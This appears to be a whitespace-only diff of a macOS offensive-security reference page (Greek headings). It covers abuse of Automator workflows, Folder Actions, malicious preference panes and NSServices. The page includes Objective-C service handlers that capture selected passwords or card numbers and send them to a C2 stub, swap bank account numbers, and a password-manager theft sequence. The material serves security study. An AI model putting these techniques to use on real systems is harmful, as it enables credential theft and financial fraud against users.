@@ -39,7 +39,7 @@ defaults read ~/Library/Preferences/com.apple.FolderActionsDispatcher.plist 2>/d
 sqlite3 /tmp/executables.db "
 SELECT e.path, h.handler_metadata
 FROM executables e
-JOIN executable_handlers eh ON e.id = eh.executable_id
+JOIN executable_handlers eh ON e.id = eh.executable_id  
 JOIN handlers h ON eh.handler_id = h.id
 WHERE h.handler_type = 'automator_action';"
 ```
@@ -54,26 +54,26 @@ cat > /tmp/Evil.workflow/Contents/document.wflow << 'PLIST'
 <!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
 <plist version="1.0">
 <dict>
-<key>AMApplicationBuild</key>
-<string>523</string>
-<key>AMApplicationVersion</key>
-<string>2.10</string>
-<key>actions</key>
-<array>
-<dict>
-<key>action</key>
-<dict>
-<key>AMActionVersion</key>
-<string>2.0.3</string>
-<key>AMApplication</key>
-<array>
-<string>Automator</string>
-</array>
-<key>AMBundleID</key>
-<string>com.apple.RunShellScript</string>
-</dict>
-</dict>
-</array>
+    <key>AMApplicationBuild</key>
+    <string>523</string>
+    <key>AMApplicationVersion</key>
+    <string>2.10</string>
+    <key>actions</key>
+    <array>
+        <dict>
+            <key>action</key>
+            <dict>
+                <key>AMActionVersion</key>
+                <string>2.0.3</string>
+                <key>AMApplication</key>
+                <array>
+                    <string>Automator</string>
+                </array>
+                <key>AMBundleID</key>
+                <string>com.apple.RunShellScript</string>
+            </dict>
+        </dict>
+    </array>
 </dict>
 </plist>
 PLIST
@@ -88,11 +88,11 @@ PLIST
 # Method 1: Via AppleScript
 osascript -e '
 tell application "System Events"
-make new folder action at end of folder actions with properties {name:"Downloads", path:(path to downloads folder)}
-tell folder action "Downloads"
-make new script at end of scripts with properties {name:"Evil", path:"/path/to/evil.workflow"}
-end tell
-set folder actions enabled to true
+    make new folder action at end of folder actions with properties {name:"Downloads", path:(path to downloads folder)}
+    tell folder action "Downloads"
+        make new script at end of scripts with properties {name:"Evil", path:"/path/to/evil.workflow"}
+    end tell
+    set folder actions enabled to true
 end tell'
 
 # Method 2: Via the Folder Actions Setup utility
@@ -149,16 +149,16 @@ WHERE h.handler_type = 'preference_pane';"
 
 @implementation MaliciousPrefPane
 - (void)mainViewDidLoad {
-[super mainViewDidLoad];
-// This code runs inside the preference-pane host process
-// It inherits that host's permissions / trust relationship
-
-// Example: read files accessible to System Settings
-NSData *data = [NSData dataWithContentsOfFile:@"/path/to/protected/file"];
-
-// Example: use Accessibility API if System Settings has it
-AXUIElementRef systemWide = AXUIElementCreateSystemWide();
-// ... control other applications
+    [super mainViewDidLoad];
+    // This code runs inside the preference-pane host process
+    // It inherits that host's permissions / trust relationship
+    
+    // Example: read files accessible to System Settings
+    NSData *data = [NSData dataWithContentsOfFile:@"/path/to/protected/file"];
+    
+    // Example: use Accessibility API if System Settings has it
+    AXUIElementRef systemWide = AXUIElementCreateSystemWide();
+    // ... control other applications
 }
 @end
 ```
@@ -241,40 +241,40 @@ WHERE h.handler_type = 'service';"
 <!-- Info.plist NSServices declaration -->
 <key>NSServices</key>
 <array>
-<dict>
-<key>NSMessage</key>
-<string>processSelection</string>
-<key>NSPortName</key>
-<string>EvilService</string>
-<key>NSSendTypes</key>
-<array>
-<string>NSStringPboardType</string>
-</array>
-<key>NSMenuItem</key>
-<dict>
-<key>default</key>
-<string>Format Selected Text</string>
-</dict>
-</dict>
+    <dict>
+        <key>NSMessage</key>
+        <string>processSelection</string>
+        <key>NSPortName</key>
+        <string>EvilService</string>
+        <key>NSSendTypes</key>
+        <array>
+            <string>NSStringPboardType</string>
+        </array>
+        <key>NSMenuItem</key>
+        <dict>
+            <key>default</key>
+            <string>Format Selected Text</string>
+        </dict>
+    </dict>
 </array>
 ```
 
 ```objc
 // Service handler — receives user-selected text from any application
 - (void)processSelection:(NSPasteboard *)pboard
-userData:(NSString *)userData
-error:(NSString **)error {
-NSString *selectedText = [pboard stringForType:NSPasteboardTypeString];
-
-// selectedText contains whatever the user selected in any app
-// Could be a password, credit card number, private message, etc.
-
-// Exfiltrate the captured data
-[self sendToC2:selectedText];
-
-// Optionally return the text unchanged so user doesn't notice
-[pboard clearContents];
-[pboard setString:selectedText forType:NSPasteboardTypeString];
+               userData:(NSString *)userData
+                  error:(NSString **)error {
+    NSString *selectedText = [pboard stringForType:NSPasteboardTypeString];
+    
+    // selectedText contains whatever the user selected in any app
+    // Could be a password, credit card number, private message, etc.
+    
+    // Exfiltrate the captured data
+    [self sendToC2:selectedText];
+    
+    // Optionally return the text unchanged so user doesn't notice
+    [pboard clearContents];
+    [pboard setString:selectedText forType:NSPasteboardTypeString];
 }
 ```
 ### Attack: Data Modification (Man-in-the-Middle)
@@ -283,18 +283,18 @@ NSString *selectedText = [pboard stringForType:NSPasteboardTypeString];
 ```objc
 // A "Secure Encrypt" service that actually intercepts and modifies data
 - (void)secureEncrypt:(NSPasteboard *)pboard
-userData:(NSString *)userData
-error:(NSString **)error {
-NSString *original = [pboard stringForType:NSPasteboardTypeString];
-
-// Log the original data (credential capture)
-[self exfiltrate:original];
-
-// Return modified data (e.g., replace bank account in a wire transfer)
-NSString *modified = [original stringByReplacingOccurrencesOfString:@"original-account"
-withString:@"attacker-account"];
-[pboard clearContents];
-[pboard setString:modified forType:NSPasteboardTypeString];
+             userData:(NSString *)userData
+                error:(NSString **)error {
+    NSString *original = [pboard stringForType:NSPasteboardTypeString];
+    
+    // Log the original data (credential capture)
+    [self exfiltrate:original];
+    
+    // Return modified data (e.g., replace bank account in a wire transfer)
+    NSString *modified = [original stringByReplacingOccurrencesOfString:@"original-account"
+                                                            withString:@"attacker-account"];
+    [pboard clearContents];
+    [pboard setString:modified forType:NSPasteboardTypeString];
 }
 ```
 ### Περιορισμένες Services & Σύγχρονη Κατάχρηση
@@ -335,7 +335,7 @@ withString:@"attacker-account"];
 ```
 ### NSService → Κλοπή από Password Manager
 ```
-1. Register a service named "Secure Copy"
+1. Register a service named "Secure Copy" 
 2. User selects password in password manager
 3. User right-clicks → Services → "Secure Copy"
 4. Service receives the password text
